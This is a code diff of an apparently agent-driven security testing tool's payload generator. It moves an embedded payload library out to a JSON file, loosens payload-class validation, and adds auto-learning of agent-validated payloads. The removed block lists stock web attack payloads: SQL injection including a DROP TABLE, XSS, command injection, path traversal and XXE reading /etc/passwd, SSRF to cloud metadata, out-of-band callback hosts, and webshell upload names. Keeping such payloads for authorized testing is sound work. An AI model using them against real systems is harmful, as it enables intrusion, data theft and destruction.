@@ -22,9 +22,13 @@ from pydantic import BaseModel, ConfigDict, Field, field_validator
 
 
 PAYLOAD_SCHEMA_VERSION = "netsec.payload_generator/1"
-PAYLOAD_LIBRARY_PATH = Path("configs/payload-library.json")
-LEARNED_PAYLOAD_PATH = Path("runtime/state/payload-learned.json")
-_payload_library_cache: tuple[dict[str, tuple[tuple[str, str], ...]], float] | None = None
+# The reviewed payload baseline and learned candidates are external data files
+# (configs/ and runtime/state/), resolved from the repository root so the code
+# never carries a second embedded copy that can drift from the data.
+_PROJECT_ROOT = Path(__file__).resolve().parents[3]
+PAYLOAD_LIBRARY_PATH = _PROJECT_ROOT / "configs" / "payload-library.json"
+LEARNED_PAYLOAD_PATH = _PROJECT_ROOT / "runtime" / "state" / "payload-learned.json"
+_payload_library_cache: tuple[str, dict[str, tuple[tuple[str, str], ...]], float] | None = None
 PayloadClass = Literal[
     "sqli",
     "xss",
@@ -46,10 +50,20 @@ class PayloadRequest(BaseModel):
     model_config = ConfigDict(extra="forbid")
 
     actor_id: str = Field(default="agent_worker", min_length=1, max_length=120)
-    payload_class: PayloadClass
+    # Not a fixed Literal: learned candidates can introduce new vulnerability
+    # classes at runtime, so any bounded class name is accepted and normalized.
+    payload_class: str = Field(min_length=1, max_length=100)
     limit: int = Field(default=20, ge=1, le=100)
     encoding: Encoding = "none"
     reason: str = Field(default="", max_length=1200)
+
+    @field_validator("payload_class")
+    @classmethod
+    def _check_payload_class(cls, value: str) -> str:
+        text = str(value or "").strip().lower().replace(" ", "_")
+        if not text or len(text) > 100:
+            raise ValueError("payload_class must be 1-100 characters")
+        return text
 
 
 def _validate_payload_value(value: str) -> str:
@@ -74,12 +88,20 @@ def _validate_payload_value(value: str) -> str:
 class PayloadLearnRequest(BaseModel):
     model_config = ConfigDict(extra="forbid")
 
-    payload_class: PayloadClass
+    payload_class: str = Field(min_length=1, max_length=100)
     value: str = Field(min_length=1, max_length=2000)
     name: str = Field(default="", max_length=200)
     source: str = Field(default="operator", max_length=200)
     reason: str = Field(default="", max_length=1200)
     actor_id: str = Field(default="operator", min_length=1, max_length=120)
+
+    @field_validator("payload_class")
+    @classmethod
+    def _check_class(cls, value: str) -> str:
+        text = str(value or "").strip().lower().replace(" ", "_")
+        if not text or len(text) > 100:
+            raise ValueError("payload_class must be 1-100 characters")
+        return text
 
     @field_validator("value")
     @classmethod
@@ -113,33 +135,39 @@ def _load_payload_library() -> dict[str, tuple[tuple[str, str], ...]]:
     path = _library_path()
     now = time.time()
     if _payload_library_cache is not None:
-        library, loaded_at = _payload_library_cache
+        cached_path, library, loaded_at = _payload_library_cache
         try:
             mtime = path.stat().st_mtime
         except OSError:
             mtime = 0.0
-        if now - loaded_at < 60.0 and mtime <= loaded_at:
+        if cached_path == str(path) and now - loaded_at < 60.0 and mtime <= loaded_at:
             return library
     try:
-        payload = json.loads(path.read_text(encoding="utf-8"))
-        classes = payload.get("classes") if isinstance(payload, dict) else None
-        if isinstance(classes, dict):
-            # A valid (possibly empty) data file is the authoritative baseline;
-            # an empty file means an empty baseline, not "fall back to embedded".
-            library: dict[str, tuple[tuple[str, str], ...]] = {}
-            for cls, items in classes.items():
-                rows = []
-                for item in items if isinstance(items, list) else ():
-                    if isinstance(item, dict) and str(item.get("value") or ""):
-                        rows.append((str(item.get("name") or "p"), str(item["value"])))
-                if rows:
-                    library[str(cls)] = tuple(rows)
-            _payload_library_cache = (library, time.time())
-            return library
-    except Exception:
-        pass
-    _payload_library_cache = (_LIBRARY, time.time())
-    return _LIBRARY
+        payload_text = path.read_text(encoding="utf-8")
+    except OSError as exc:
+        raise FileNotFoundError(
+            f"payload library baseline missing at {path}; "
+            f"set NETSEC_PAYLOAD_LIBRARY_PATH to an existing data file"
+        ) from exc
+    try:
+        payload = json.loads(payload_text)
+    except json.JSONDecodeError as exc:
+        raise ValueError(f"payload library baseline {path} is not valid JSON: {exc}") from exc
+    classes = payload.get("classes") if isinstance(payload, dict) else None
+    if not isinstance(classes, dict):
+        raise ValueError(f"payload library baseline {path} must contain a 'classes' object")
+    # A valid (possibly empty) data file is the authoritative baseline; an
+    # empty file means an empty baseline, never an embedded fallback.
+    library: dict[str, tuple[tuple[str, str], ...]] = {}
+    for cls, items in classes.items():
+        rows = []
+        for item in items if isinstance(items, list) else ():
+            if isinstance(item, dict) and str(item.get("value") or ""):
+                rows.append((str(item.get("name") or "p"), str(item["value"])))
+        if rows:
+            library[str(cls)] = tuple(rows)
+    _payload_library_cache = (str(path), library, time.time())
+    return library
 
 
 def _read_learned_payloads() -> list[dict[str, Any]]:
@@ -193,6 +221,51 @@ def _merge_into_payload_library(payload_class: str, entries: list[dict[str, Any]
         path.write_text(json.dumps(payload, ensure_ascii=False, indent=2), encoding="utf-8")
 
 
+def auto_learn_payload_candidates(candidates: Any) -> int:
+    """Persist model-validated payloads as learned candidates.
+
+    System grows with real use: a confirmed validation that recorded the
+    payload it used becomes a candidate here; admin approval persists it into
+    the reviewed baseline file."""
+    items = candidates if isinstance(candidates, list) else []
+    if not items:
+        return 0
+    entries = _read_learned_payloads()
+    existing = {
+        _learned_entry_id(str(e.get("payload_class") or ""), str(e.get("value") or ""))
+        for e in entries
+    }
+    added = 0
+    for item in items:
+        if not isinstance(item, dict):
+            continue
+        value = str(item.get("value") or "")
+        try:
+            value = _validate_payload_value(value)
+        except ValueError:
+            continue
+        payload_class = str(item.get("payload_class") or "custom").strip().lower()[:100] or "custom"
+        entry_id = _learned_entry_id(payload_class, value)
+        if entry_id in existing:
+            continue
+        entries.append(
+            {
+                "entry_id": entry_id,
+                "payload_class": payload_class,
+                "name": f"agent-validated-{payload_class}",
+                "value": value,
+                "source": str(item.get("source") or "agent_validation"),
+                "status": "candidate",
+                "learned_at": datetime.now(timezone.utc).isoformat(),
+            }
+        )
+        existing.add(entry_id)
+        added += 1
+    if added:
+        _write_learned_payloads(entries)
+    return added
+
+
 def _learned_entry_id(payload_class: str, value: str) -> str:
     return f"learned-payload-{hashlib.sha256(f'{payload_class}:{value}'.encode()).hexdigest()[:16]}"
 
@@ -237,76 +310,4 @@ def _encode(value: str, encoding: str) -> str:
     return value
 
 
-_LIBRARY: dict[str, tuple[tuple[str, str], ...]] = {
-    "sqli": (
-        ("single-quote", "'"),
-        ("boolean-true", "' OR '1'='1"),
-        ("boolean-false", "' AND '1'='2"),
-        ("union", "' UNION SELECT NULL--"),
-        ("stacked", "'; DROP TABLE x--"),
-        ("time", "' OR SLEEP(5)--"),
-    ),
-    "xss": (
-        ("reflected", "<script>alert(1)</script>"),
-        ("img-onerror", "<img src=x onerror=alert(1)>"),
-        ("svg", "<svg/onload=alert(1)>"),
-        ("event-handler", "\"><svg/onload=alert(1)>"),
-    ),
-    "command_injection": (
-        ("semicolon", "; id"),
-        ("pipe", "| id"),
-        ("and", "&& id"),
-        ("newline", "%0a id"),
-        ("backtick", "`id`"),
-        ("subshell", "$(id)"),
-    ),
-    "ssti": (
-        ("basic", "{{7*7}}"),
-        ("jinja", "{{config}}"),
-        ("twig", "{{7*'7'}}"),
-        ("freemarker", "${7*7}"),
-    ),
-    "path_traversal": (
-        ("dotdot", "../../../../etc/passwd"),
-        ("encoded", "%2e%2e%2f%2e%2e%2fetc%2fpasswd"),
-        ("double-url", "..%252f..%252fetc%252fpasswd"),
-        ("windows", "..\\..\\..\\windows\\win.ini"),
-    ),
-    "lfi": (
-        ("php-filter", "php://filter/convert.base64-encode/resource=/etc/passwd"),
-        ("data", "data://text/plain;base64,PD9waHAgZWNobyBwaHB1bmluZygpOz8+"),
-    ),
-    "xxe": (
-        ("external-entity", '<?xml version="1.0"?><!DOCTYPE x [<!ENTITY e SYSTEM "file:///etc/passwd">]><x>&e;</x>'),
-        ("oob", '<?xml version="1.0"?><!DOCTYPE x [<!ENTITY e SYSTEM "http://CALLBACK/">]><x>&e;</x>'),
-    ),
-    "ssrf": (
-        ("localhost", "http://127.0.0.1"),
-        ("metadata", "http://169.254.169.254/latest/meta-data/"),
-        ("dns-oob", "http://CALLBACK/"),
-        ("ipv6", "http://[::1]/"),
-    ),
-    "open_redirect": (
-        ("absolute", "//evil.example"),
-        ("protocol", "https://evil.example"),
-        ("backslash", "/\\evil.example"),
-        ("at-sign", "https://legit.example@evil.example/"),
-    ),
-    "file_upload": (
-        ("php-double", "shell.php.jpg"),
-        ("php-null", "shell.php%00.jpg"),
-        ("php-case", "shell.PHP"),
-        ("polyglot", "shell.php.png"),
-    ),
-    "idor": (
-        ("zero", "0"),
-        ("one", "1"),
-        ("negative", "-1"),
-        ("max-int", "2147483647"),
-        ("uuid-zero", "00000000-0000-0000-0000-000000000000"),
-    ),
-    "jwt_none": (
-        ("alg-none", '{"alg":"none","typ":"JWT"}'),
-        ("alg-nonsense", '{"alg":"nonsense","typ":"JWT"}'),
-    ),
-}
+
